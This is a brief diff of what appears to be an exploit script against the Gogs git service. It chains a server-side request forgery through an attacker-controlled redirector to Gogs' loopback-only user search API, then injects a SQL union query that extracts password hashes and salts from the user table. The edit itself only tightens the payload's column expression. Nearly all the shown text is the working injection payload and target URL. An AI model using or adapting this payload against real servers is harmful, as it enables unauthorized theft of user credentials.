@@ -102,7 +102,7 @@ def main() -> None:
 
     # Send the normal Webhook Test request to an attacker-controlled redirector.
     # The redirect destination is the target's loopback-only Gogs search API.
-    columns = ["1", "2", "description || ':' || passwd || ':' || salt"]
+    columns = ["1", "2", "description||':'||passwd||':'||salt"]
     columns += [str(index) for index in range(4, 28)]
     injection = "')/**/union/**/all/**/select/**/" + ",".join(columns) + "/**/from/**/user--/**/-"
     gogs_url = "http://127.0.0.1:3000/api/v1/users/search?q=" + quote(injection, safe="")
